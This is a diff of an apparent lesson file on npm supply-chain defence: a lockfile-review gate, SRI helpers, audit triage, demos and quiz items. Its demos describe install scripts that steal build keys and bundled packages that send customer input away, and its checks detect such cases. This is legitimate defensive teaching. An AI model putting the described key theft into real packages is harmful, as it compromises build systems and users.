-      { label: 'gate.js: reads the lockfile for you', lang: 'js',
-        code: `// Runs in each pull request: what does this change to the lockfile really bring in?
-const DAY = 86_400_000;
-const name = path => path.slice(path.lastIndexOf('node_modules/') + 13);
-
-// One letter more, fewer, different or swapped: lodahs, reactt
-export function nearly(a, b) {
-  if (a === b || Math.abs(a.length - b.length) > 1) return false;
-  let i = 0;
-  while (i < a.length && a[i] === b[i]) i++;
-  const [x, y] = [a.slice(i), b.slice(i)];
-  return x.slice(1) === y || x === y.slice(1) || x.slice(1) === y.slice(1)
-    || (x[0] === y[1] && x[1] === y[0] && x.slice(2) === y.slice(2));
-}
-
-export async function review(before, after, { publishedAt, known, now = Date.now(), days = 7,
-  registry = 'https://registry.npmjs.org/' }) {
-  const found = [];
-  for (const [path, p] of Object.entries(after.packages)) {
-    if (!path || p.link) continue;
-    const old = before.packages[path], id = name(path), say = why => found.push(\`\${id}@\${p.version}: \${why}\`);
-    if (old && old.version === p.version && old.integrity !== p.integrity) say('same version, other content');
-    if (old && old.integrity === p.integrity && old.resolved === p.resolved) continue;      // nothing new here
-
-    const real = p.name ?? id, file = \`\${real.split('/').pop()}-\${p.version}.tgz\`;
-    if (!p.integrity) say('no fingerprint');
-    if (p.resolved !== \`\${registry}\${real}/-/\${file}\`) say(\`comes from \${p.resolved}\`);
-    if (p.hasInstallScript && !old?.hasInstallScript) say('wants to run a script while installing');
-    if (!old) {
-      const twin = known.find(k => nearly(real, k));
-      say(twin ? \`new, and nearly called \${twin}\` : 'new');
-    }
-    const age = (now - await publishedAt(real, p.version)) / DAY;
-    if (!(age >= days)) say(\`only \${Math.max(0, Math.floor(age)) || 0} days old\`);
-  }
-  return found;
-}`,
-        notes: [
-          '`publishedAt` asks the registry: the answer for a package has a field `time` with a date for each version.',
-          '`known` is a list of the few thousand most used names.',
-          'The findings are written as a comment on the pull request. Whether they block is up to you. For "comes from" and "other content" they should.'
-        ] },
-      { label: 'sri.js: the seal', lang: 'js',
-        code: `// After building: a fingerprint for each file that the page loads.
-import { createHash } from 'node:crypto';
-
-export const fingerprint = bytes => \`sha384-\${createHash('sha384').update(bytes).digest('base64')}\`;
-
-export function scriptTag(url, bytes) {
-  return \`<script src="\${url}" integrity="\${fingerprint(bytes)}" crossorigin="anonymous" defer></script>\`;
-}
-
-// What the browser does with it: only the strongest kind counts, one match is enough.
-export function fits(bytes, integrity) {
-  const all = integrity.trim().split(/\\s+/).map(x => /^(sha256|sha384|sha512)-([^?]+)/.exec(x)).filter(Boolean);
-  if (!all.length) return true;                                     // nothing it understands: no check!
-  const best = all.map(m => m[1]).sort().at(-1);
-  return all.some(([, kind, hash]) => kind === best && createHash(kind).update(bytes).digest('base64') === hash);
-}`,
-        notes: [
-          '`fits` imitates the browser, so that one can test. You do not need it in the page.',
-          'A trap: if the value contains only kinds that the browser does not know, it does not check at all. A typing mistake in `sha384-` therefore switches the protection off silently.',
-          'For modules there is `integrity` in the import map as well. And the header `Integrity-Policy` can demand that each script has a fingerprint.'
-        ] },
-      { label: 'triage.js: which warning first?', lang: 'js',
-        code: `// 40 alarms. Which ones reach our customers, which ones our build machine, and which nobody?
-//   audit:   the answer of \`npm audit --json\`
-//   lock:    package-lock.json
-//   shipped: names of the packages that are in the files for the browser
-export function shippedPackages(metafile) {                         // from esbuild: { metafile: true }
-  const names = new Set();
-  for (const out of Object.values(metafile.outputs))
-    for (const [file, { bytesInOutput }] of Object.entries(out.inputs)) {
-      const m = /.*node_modules\\/((?:@[^/]+\\/)?[^/]+)/.exec(file);
-      if (m && bytesInOutput > 0) names.add(m[1]);                   // imported, but shaken off: not shipped
-    }
-  return names;
-}
-
-const weight = { critical: 4, high: 3, moderate: 2, low: 1, info: 0 };
-
-export function triage(audit, lock, shipped) {
-  return Object.values(audit.vulnerabilities).map(v => {
-    const places = v.nodes.map(n => lock.packages[n]).filter(Boolean);
-    const where = shipped.has(v.name) ? 'browser' : places.some(p => !p.dev) ? 'server' : 'build';
-    return { name: v.name, severity: v.severity, where, fix: Boolean(v.fixAvailable) };
-  }).sort((a, b) => ['browser', 'server', 'build'].indexOf(a.where) - ['browser', 'server', 'build'].indexOf(b.where)
-    || weight[b.severity] - weight[a.severity]);
-}`,
-        notes: [
-          'If you use another bundler: nearly all of them can write a list of which file went into which bundle.',
-          '"server" also contains packages that are listed under `dependencies` but only used when building. Move them to `devDependencies`, then the list gets more honest.'
-        ] }
+    walk: [
+      'The program that reads the change to the lockfile in each pull request:',
+      { code: { label: 'lock-review.js', lang: 'js', src: "export function review(before, after, { registry = 'https://registry.npmjs.org/', known = [] } = {}) {\n  const found = [];\n  for (const [path, p] of Object.entries(after.packages)) {\n    const old = before.packages[path];\n    if (!path || p.link) continue;                                               // our own project\n    if (old && old.integrity === p.integrity && old.resolved === p.resolved) continue;\n\n    const name = path.split('node_modules/').at(-1);\n    const say = why => found.push(`${name}@${p.version}: ${why}`);\n    if (!old) say('new');\n    const like = known.find(k => k !== name && nearly(k, name));\n    if (!old && like) say(`looks like ${like}`);\n    if (old?.version === p.version) say('same version, other content');\n    if (!p.integrity) say('no fingerprint');\n    if (!p.resolved?.startsWith(registry)) say(`comes from ${p.resolved}`);\n    if (p.hasInstallScript && !old?.hasInstallScript) say('wants to run a script');\n  }\n  return found;                                                                   // empty: say nothing\n}\n\nfunction nearly(a, b) {                                                           // one letter more, less, or different\n  if (Math.abs(a.length - b.length) > 1) return false;\n  let i = 0;\n  while (i < a.length && a[i] === b[i]) i++;\n  const rest = (x, y) => a.slice(i + x) === b.slice(i + y);\n  return rest(1, 1) || rest(1, 0) || rest(0, 1);\n}" } },
+      'And the fingerprint for a script tag:',
+      { code: { label: 'sri.js', lang: 'js', src: "import { createHash } from 'node:crypto';\n\nexport const integrity = content => 'sha384-' + createHash('sha384').update(content).digest('base64');\n\nexport function scriptTag(url, content) {\n  return `<script src=\"${url}\" integrity=\"${integrity(content)}\" crossorigin=\"anonymous\"></script>`;\n}" } },
+      { lines: { title: 'What to notice', lang: 'js', rows: [
+        ["old?.version === p.version", 'A published version never changes. If the content is a different one, stop at once.'],
+        ['p.resolved?.startsWith(registry)', 'Somebody could have entered another address in the lockfile.'],
+        ['crossorigin="anonymous"', 'Without it the browser cannot check, and blocks the script.']
+      ] } }
+    ],
+    mistakes: [
+      { wrong: '`npm install` in the pipeline.', right: '`npm ci`.' },
+      { wrong: 'Always the newest version on the first day.', right: 'Wait seven days, others discover the bad ones.' },
+      { wrong: '"We have a lockfile, so we are safe."', right: 'It says "the same", not "good".' },
+      { wrong: '`integrity` on a script that its maker keeps changing.', right: 'It breaks at the next update. Copy it or keep it away.' },
+      { wrong: 'Keys in the same step in which foreign packages run.', right: 'Build without keys, publish without foreign code.' }
+    ],
+    say: [
+      'I think along the path of the code: author, npm, our computers, our files, the browser. At each station I put something small in the way.',
+      'The most dangerous moment is installing, because foreign code can run there beside our keys. So install scripts are off, and the build step has no keys. We install with `npm ci` and only take versions that are at least a week old.',
+      'A lockfile guarantees that it is the same, not that it is good. So a program reads each change: new packages, similar names, new scripts, other sources.',
+      'For scripts from other servers I use SRI if the file never changes. The others stay away from pages with a password or a card. I sort audit warnings first by place, then by severity.'
+    ],
+    follow: [
+      ['Is it not dangerous to take security updates a week late?', 'For real, known gaps there is an exception by hand, with a second person. For everything else, the danger of a fresh malicious version is greater than that of a week of delay.'],
+      ['Could one not put all packages into the repository?', 'It is possible, and then nothing changes unnoticed. But then nobody reads the changes of 100,000 lines either. The lockfile with fingerprints does the same with less.'],
+      ['What about packages suggested by an AI?', 'Look each one up: does it exist, since when, who uses it? Invented names are registered by others on purpose. The program above reports each new name.'],
+      ['Which measure first?', '`ignore-scripts=true` and `npm ci`. Two lines, one afternoon, and the two most frequent ways are closed.']
+    ],
+    quiz: [
+      ['When does foreign code run for the first time?', 'When installing, by an install script.'],
+      ['What does the lockfile guarantee?', 'That it is the same content, not that it is good.'],
+      ['Why wait seven days?', 'Most malicious versions are discovered by then.'],
+      ['What does `integrity` do?', 'The browser refuses the script if its content is different.'],
+      ['For which scripts is it unsuitable?', 'For those whose maker keeps changing them.'],
+      ['By what do you sort audit warnings first?', 'By place: browser, server, or only when building.']
+    ],
+    takeaways: [
+      'You trust more people than you know.',
+      'It begins when installing.',
+      'The same is not the same as good.',
+      'Let others be the first.',
+      'Five small walls.'
+    ],
+    figures: [
+      {
+        id: 'chain', viewBox: '0 0 360 190', title: 'The path, and what stands in the way',
+        desc: 'Author, npm, computer, bundle, visitor with walls.',
+        caption: 'Above the stations, below what you put in the way there.',
+        svg: `${[['author', 'f-grey', 'fewer', 'packages'], ['npm', 'f-grey', 'wait', '7 days'], ['build', 'f-yellow', 'no scripts', 'no keys'], ['files', 'f-blue', 'lockfile', 'review'], ['visitor', 'f-green', 'SRI', 'CSP']].map(([n, c, a, b], i) => B(4 + i * 72, 22, 62, 48, c, n) + (i ? `<path class="d-line" d="M${-5 + i * 72} 46 H${3 + i * 72}"/>` : '') + `<path class="d-line d-dash" d="M${35 + i * 72} 74 V112"/>` + T(35 + i * 72, 132, a, 'd-dim d-small d-mid') + T(35 + i * 72, 152, b, 'd-dim d-small d-mid')).join('')}`
+      }
+    ],
+    steppers: [
+      {
+        id: 'wait', viewBox: '0 0 360 130', title: 'A malicious version, day by day',
+        desc: 'Day 0 published, day 1 discovered, day 2 removed, day 7 you look.',
+        svg: frames([[0, 'published', 'f-red', 'Day 0: the malicious version 2.1.5 appears. Whoever always takes the newest has it now.'], [1, 'discovered', 'f-yellow', 'Day 1: somebody notices strange requests and reports it.'], [2, 'removed', 'f-green', 'Day 2: npm removes the version.'], [7, 'you look', 'f-green', 'Day 7: you look for versions that are at least a week old. This one no longer exists.']].map(([d, s, c, t]) => [t, `<path class="d-line" d="M20 92 H340"/>${[0, 1, 2, 3, 4, 5, 6, 7].map(i => `<circle class="${i === d ? c : 'f-grey'}" cx="${36 + i * 41}" cy="92" r="${i === d ? 9 : 5}"/>` + T(36 + i * 41, 122, String(i), 'd-dim d-small d-mid')).join('')}${B(Math.min(236, Math.max(4, 36 + d * 41 - 55)), 16, 110, 44, c, s)}`]))
+      }
     ],
     demos: [
       {
-        title: 'Monday, 9 o\'clock',
-        intro: 'Version 1.0.1 has been out for three hours. Choose what Brambleby has set up, and see how far it gets.',
-        markup: `<div class="demo-controls"><label><input type="checkbox" value="wait"> wait 7 days</label><label><input type="checkbox" value="lock"> lockfile and npm ci</label><label><input type="checkbox" value="scripts"> no install scripts</label><label><input type="checkbox" value="gate"> gate reads the lockfile</label><label><input type="checkbox" value="csp"> CSP with connect-src</label><label><input type="checkbox" class="sc-up"> Fergus updates on purpose</label></div>
-          <div class="demo-stage"><ol class="sc-list"></ol></div><p class="demo-readout sc-read" aria-live="polite"></p>`,
-        css: '.sc-list{margin:0;padding-left:22px;font-size:14px;display:grid;gap:6px}',
+        title: 'Five walls',
+        intro: 'Five attacks. Which walls stop which?',
+        markup: `<div class="demo-controls"><label><input type="checkbox" class="fw" value="s"> no install scripts</label><label><input type="checkbox" class="fw" value="w"> wait 7 days, npm ci</label><label><input type="checkbox" class="fw" value="r"> review of the lockfile</label><label><input type="checkbox" class="fw" value="i"> SRI</label><label><input type="checkbox" class="fw" value="c"> CSP connect-src</label></div><div class="demo-stage"><ul class="fw-l"></ul></div><p class="demo-readout fw-r" aria-live="polite"></p>`,
+        css: '',
         js(root, G) {
-          const $ = s => root.querySelector(s), on = v => root.querySelector(`input[value=${v}]`).checked;
-          function show() { const rows = [], up = $('.sc-up').checked; let end = ''; const stop = t => { rows.push(t); end = 'It never got into the shop.'; };
-            if (on('lock') && !up) stop('npm ci installs 1.0.0, as written down.'); else { rows.push(up ? 'Fergus asks for the newest version.' : 'npm install finds ^1.0.0 and looks for something newer.'); if (on('wait')) stop('1.0.1 is three hours old. npm takes 1.0.0.'); else { rows.push('1.0.1 is downloaded.'); const key = !on('scripts'); rows.push(key ? 'Its script runs and reads the key for the live server.' : 'Its script does not run.'); if (on('gate')) { rows.push('In the pull request it says: wants to run a script, 0 days old. Fergus stops.'); end = key ? 'The shop is safe, but the key is gone: exchange it today.' : 'It never got into the shop.'; } else { rows.push('It is built in and gets to the customers.', on('csp') ? 'It wants to send data to a foreign address. The browser refuses.' : 'It sends what people type to a foreign address.'); end = [key ? 'The key is stolen.' : '', on('csp') ? 'The data of the customers stays, this time.' : 'The data of the customers is stolen.'].filter(Boolean).join(' '); } } }
-            G.put($('.sc-list'), rows.map(t => G.el('li', {}, t))); G.put($('.sc-read'), end); }
-          for (const i of root.querySelectorAll('input')) i.addEventListener('change', show); show();
+          const $ = s => root.querySelector(s); const Q = [['New version steals keys when installing', 's', 'w'], ['Package "reacct" instead of "react"', 'r'], ['Script on another server is exchanged', 'i', 'c'], ['Hidden change in the lockfile', 'r'], ['Package in the bundle sends entries away', 'w', 'c']];
+          function draw() { const h = new Set([...root.querySelectorAll('.fw:checked')].map(x => x.value)); let n = 0; $('.fw-l').replaceChildren(...Q.map(([t, ...w]) => { const k = w.filter(x => h.has(x)).length; n += k > 0; const li = document.createElement('li'); li.textContent = t + ': ' + (k ? 'stopped' + (k > 1 ? ' twice' : '') : 'gets through'); return li; })); G.put($('.fw-r'), n + ' of 5 stopped with ' + h.size + (h.size === 1 ? ' wall.' : ' walls.')); }
+          root.addEventListener('change', draw); draw();
         },
-        read: 'Tick only the gate: the shop is saved, and the key is gone all the same. The script was faster than the review.'
+        read: 'Find the smallest number of walls that stops all five.'
       },
       {
-        title: 'The seal',
-        intro: 'Change the file, and see what the browser does. The fingerprint here is shortened and only for play.',
-        markup: `<div class="demo-controls"><label>Contents of pay.js <input type="text" class="sl-t" value="pay()" spellcheck="false" autocomplete="off"></label><button type="button" class="demo-btn sl-seal">Seal this version</button><label><input type="checkbox" class="sl-c" checked> crossorigin and header</label></div>
-          <div class="demo-stage"><ul class="sl2-list"></ul></div><p class="demo-readout sl2-read" aria-live="polite"></p>`,
-        css: '.sl2-list{margin:0;padding-left:20px;font:13px ui-monospace,monospace;display:grid;gap:6px;overflow-wrap:anywhere}',
+        title: 'How urgent?',
+        intro: 'A warning from npm audit. What do you do?',
+        markup: `<div class="demo-stage"><b class="ur-q"></b></div><div class="demo-controls"><button type="button" data-a="2">Today</button><button type="button" data-a="1">In the next weekly update</button><button type="button" data-a="0">Postpone, with a reason and a date</button><button type="button" class="ur-n">Next</button></div><p class="demo-readout ur-r" aria-live="polite"></p>`,
+        css: '',
         js(root, G) {
-          const $ = s => root.querySelector(s), print = t => { let a = 2166136261, b = 5381; for (const c of t) { a = Math.imul(a ^ c.charCodeAt(0), 16777619); b = Math.imul(b, 33) ^ c.charCodeAt(0); } a = Math.imul(a ^ a >>> 15, 2246822507); b = Math.imul(b ^ b >>> 13, 3266489909); return ((a ^ a >>> 13) >>> 0).toString(36).padStart(7, '0') + ((b ^ b >>> 16) >>> 0).toString(36).padStart(7, '0'); }; let seal = print('pay()');
-          function show() { const now = print($('.sl-t').value), cors = $('.sl-c').checked; G.put($('.sl2-list'), [G.el('li', {}, `in the script tag: play-${seal}`), G.el('li', {}, `of the file:       play-${now}`)]); G.put($('.sl2-read'), !cors ? 'Not loaded at all: without CORS the browser may not check, so it refuses.' : now === seal ? 'Fits. The script runs.' : 'Does not fit. The script is not run.'); }
-          $('.sl-t').addEventListener('input', show); $('.sl-c').addEventListener('change', show); $('.sl-seal').addEventListener('click', () => { seal = print($('.sl-t').value); show(); }); show();
+          const $ = s => root.querySelector(s), N = ['Postpone it.', 'Next update.', 'Today.']; const Q = [['Critical, in the program that signs people in on the server', 2, 'It is reachable from outside.'], ['High, in a tool that only counts lines when building', 0, 'It only sees your own files.'], ['Low, in the browser: a slow search pattern', 1, 'It concerns only the visitor themselves.'], ['Critical, in a test tool', 0, 'Unless it runs in the pipeline beside the keys. Check this.'], ['High, in the browser: Markdown lets scripts through', 2, 'If foreign people write the texts, this is XSS.']]; let at = 0;
+          const draw = () => { G.put($('.ur-q'), Q[at][0]); G.put($('.ur-r'), 'Warning ' + (at + 1) + ' of ' + Q.length); };
+          for (const b of root.querySelectorAll('[data-a]')) b.addEventListener('click', () => { const [, a, w] = Q[at]; G.put($('.ur-r'), (+b.dataset.a === a ? 'Right. ' : N[a] + ' ') + w); });
+          $('.ur-n').addEventListener('click', () => { at = (at + 1) % Q.length; draw(); }); draw();
         },
-        read: 'Add a single character. Then seal the wrong version: the browser is satisfied. A seal says "the same", not "good".'
+        read: 'Ask twice: does it reach somebody from outside? And can that person influence it?'
       }
     ],
-    mistakes: [
-      { wrong: '`npm install` on the build machine.', right: '`npm ci`. It installs what is written down, or nothing.' },
-      { wrong: 'Always the newest version on the day it comes out.', right: 'Wait seven days. Others find the bad ones for you.' },
-      { wrong: 'Install scripts for all packages.', right: 'Off, and a short list of exceptions.' },
-      { wrong: 'Scrolling past the lockfile in the review.', right: 'A program reads it and only says what is unusual.' },
-      { wrong: '`integrity` on a script that its maker updates in place.', right: 'It breaks at the next update. Copy it, or keep it away from sensitive pages.' },
-      { wrong: '`npm audit fix --force`.', right: 'Installs new main versions without testing. Sort by place, then update deliberately.' },
-      { wrong: 'Keys in the same build step in which foreign packages run.', right: 'Two steps: building without keys, publishing without foreign code.' }
-    ],
-    say: [
-      'I think in stations: maker, registry, our computers, our files, browser. At each one there is something small in the way. The most dangerous moment is the installation, because foreign code can run there next to our keys. So install scripts are off, and the build step has no keys.',
-      'We install with `npm ci` from the lockfile, and only take versions that are at least a week old. The lockfile guarantees that it is the same thing, not that it is good. That is why a small program reads each change to it: new packages, similar names, new install scripts, other sources, very young versions.',
-      'For scripts from other servers I use SRI if the file never changes, or copy it to our own server. Scripts that change all the time stay away from pages with a password or a card. The CSP limits where data can go.',
-      'I sort `npm audit` by place first: is the package in the files for the browser, on the server, or only in the build? The bundler can tell us. Then by severity. Whatever is postponed gets a reason and a date, so that the list is normally empty.'
-    ],
-    follow: [
-      ['Isn\'t it dangerous to take security updates seven days late?', 'For these there is an exception, for exactly this package and by hand. Most updates are no security updates, though. And a published weakness in a frontend package is rarely exploited within hours, whereas a hijacked package strikes at the first `npm install`. Weigh up the two: the waiting time costs little in the first case, and prevents a lot in the second. Your robot for updates usually has a setting for both.'],
-      ['What does a signed proof of origin for a package bring?', 'Some packages are published with a proof (npm calls it provenance): "this archive was built from this commit by this pipeline". With it one can notice if somebody has published from their own computer with a stolen password. That would have helped with `ink-names`. It says nothing about whether the commit is good. If a package has always had this proof, and the new version has not, that is a very good reason for an alarm. Put it into the gate.'],
-      ['Can one not simply lock the packages into the repository?', 'You can check in `node_modules` or keep a registry of your own that stores copies. Both help if the registry is down or a version disappears. They do not help against a malicious version: you then have a copy of the malicious one. A registry of your own is still worth it for larger companies, as it is **one** place for the waiting time and for blocking a package for all projects at once.'],
-      ['What about AI tools that suggest packages?', 'They sometimes invent names that sound right. Somebody can register such names and wait. So the same rule applies as for a tip from a colleague: look at the package first, its age, its maker, its number of downloads. The gate shows each new package, no matter who suggested it. And if an AI agent itself runs `npm install`, then in an environment without keys and with install scripts switched off.'],
-      ['How do you convince a team that this is worth it?', 'With an exercise of 20 minutes. Write a harmless package with an install script that prints the names of all environment variables, only the names. Install it on the build machine, and look at the list together. Usually there are eight to twelve keys on it, and somebody says: "Why is **that one** in there?" After that nobody asks about the point any more. And four of the five measures are one line each.']
-    ],
-    quiz: [
-      ['When does a malicious package run for the first time?', 'When installing, on your own computer and the build machine, through its install script.'],
-      ['The registry delivers a different archive for the same version. What does `npm ci` do?', 'It stops with `EINTEGRITY`, because the fingerprint is in the lockfile.'],
-      ['Somebody changes address and fingerprint in the lockfile itself. What does `npm ci` do?', 'It installs the other archive without a warning. That is what the gate in the review is for.'],
-      ['When should you not use `integrity`?', 'With a file that changes under the same address.'],
-      ['A critical warning in a lint tool, a moderate one in the HTML cleaner of the page. Which first?', 'The one in the page. The place counts first, then the severity.'],
-      ['What does SRI say about a file which you have sealed yourself after it had been poisoned?', 'That it fits. A seal says "the same", not "good".'],
-      ['Why two build steps?', 'In the one with foreign code there are no keys, and in the one with keys there is no foreign code.']
-    ],
-    takeaways: [
-      'Most of your app was written by strangers.',
-      'Foreign code first runs when installing.',
-      'Install scripts off, short list of exceptions.',
-      'Seven days old, or not at all.',
-      '`npm ci`, and a program reads the lockfile.',
-      'Seal only what never changes.',
-      'With a password or card: only our own code.',
-      'Warnings: first the place, then the severity.'
-    ],
+    prereqs: [['security-headers-csp', 'from where the page may load'], ['xss', 'what foreign code can do on the page'], ['mfe-partner-remote-checkout-sandbox', 'a window for partners']],
     related: ['security-headers-csp', 'xss', 'trusted-types-dom-sinks', 'mfe-partner-remote-checkout-sandbox', 'tame-third-party-scripts'],
     staff: [
       '"Do we have it?" has to take five minutes.',
@@ -392,11 +228,8 @@ export function triage(audit, lock, shipped) {
       ['esbuild: Metafile', 'https://esbuild.github.io/api/#metafile']
     ],
     portal: {
-      good: [
-        'Foreign code first runs **while installing**, next to your keys: `ignore-scripts=true` (npm 12 has this by default), `min-release-age=7`, `npm ci`. The lockfile says \"the same\", not \"good\", and a tampered lockfile is installed without a warning, so a small program reads each change: new package, similar name, new script, other source, too young.',
-        'SRI (`integrity` + `crossorigin`) only for files that **never change**; otherwise copy them. No foreign scripts on pages with a password or card; `connect-src` as the last wall. `npm audit`: sort by **place** (browser, server, build; ask the bundler), then severity. Build without keys, publish without foreign code.'
-      ],
-      code: { lang: 'js', tags: ['npm', 'lockfile', 'supply-chain', 'sri'], src: "// In each pull request: what does the change to package-lock.json bring in?\nexport function review(before, after, registry = 'https://registry.npmjs.org/') {\n  const found = [];\n  for (const [path, p] of Object.entries(after.packages)) {\n    const old = before.packages[path];\n    if (!path || p.link) continue;\n    if (old && old.integrity === p.integrity && old.resolved === p.resolved) continue;\n\n    const say = why => found.push(`${path}@${p.version}: ${why}`);\n    if (!old) say('new');\n    if (old?.version === p.version) say('same version, other content');\n    if (!p.integrity) say('no fingerprint');\n    if (!p.resolved?.startsWith(registry)) say(`comes from ${p.resolved}`);\n    if (p.hasInstallScript && !old?.hasInstallScript) say('wants to run a script');\n  }\n  return found;                                            // empty: say nothing\n}" }
+      good: ['Foreign code runs for the first time **when installing**, beside your keys: `ignore-scripts=true`, `min-release-age=7`, and `npm ci` in the pipeline. The lockfile says "the same", not "good". So a small program reads each change: new package, similar name, same version with other content, new script, another source.', 'SRI (`integrity` and `crossorigin`) only for files that **never change**, otherwise copy them. No foreign scripts on pages with a password or card, and `connect-src` as the last wall. Sort `npm audit` first by **place** (browser, server, build), then by severity. Build without keys, publish without foreign code.'],
+      code: { lang: 'js', tags: ['npm', 'lockfile', 'supply chain', 'sri'], src: "// in each pull request: what does the change to package-lock.json bring in?\nexport function review(before, after, registry = 'https://registry.npmjs.org/') {\n  const found = [];\n  for (const [path, p] of Object.entries(after.packages)) {\n    const old = before.packages[path];\n    if (!path || p.link) continue;\n    if (old && old.integrity === p.integrity && old.resolved === p.resolved) continue;\n    const say = why => found.push(`${path}@${p.version}: ${why}`);\n    if (!old) say('new');\n    if (old?.version === p.version) say('same version, other content');\n    if (!p.integrity) say('no fingerprint');\n    if (!p.resolved?.startsWith(registry)) say(`comes from ${p.resolved}`);\n    if (p.hasInstallScript && !old?.hasInstallScript) say('wants to run a script');\n  }\n  return found;                                            // empty: say nothing\n}" }
     }
   });
 })();
